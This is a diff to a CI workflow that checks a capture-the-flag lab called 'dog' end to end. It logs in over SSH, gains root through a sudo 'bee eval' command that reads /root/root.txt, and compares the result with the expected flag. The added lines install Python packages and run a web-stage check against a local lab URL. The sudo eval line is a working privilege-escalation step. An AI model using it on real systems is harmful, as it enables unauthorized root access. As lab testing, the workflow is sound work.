@@ -62,5 +62,10 @@ jobs:
           root_flag="$(sshpass -p "$password" ssh "${ssh_opts[@]}" johncusack@127.0.0.1 'cd /var/www/html && sudo -n /usr/local/bin/bee --root=/var/www/html eval "echo file_get_contents(\"/root/root.txt\");"' | tr -d '\r')"
           test "$root_flag" = "$(cat labs/dog/flags/root.txt)"
           echo "SSH User and real sudo Bee Root Flag exact matches: PASS"
+          python3 -m pip install -q requests==2.32.5 beautifulsoup4==4.13.4
+          DOG_URL=http://127.0.0.1:18080/ \
+          DOG_ADMIN_PASSWORD="$password" \
+          DOG_FLAG_WEB="$(cat labs/dog/flags/web.txt)" \
+          python3 labs/dog/tests/web_stage.py
           docker stats --no-stream dog-stage-ci --format 'TARGET_MEMORY={{.MemUsage}} PIDS={{.PIDs}}'
           docker image inspect --format 'IMAGE_BYTES={{.Size}}' dog-stage-ci
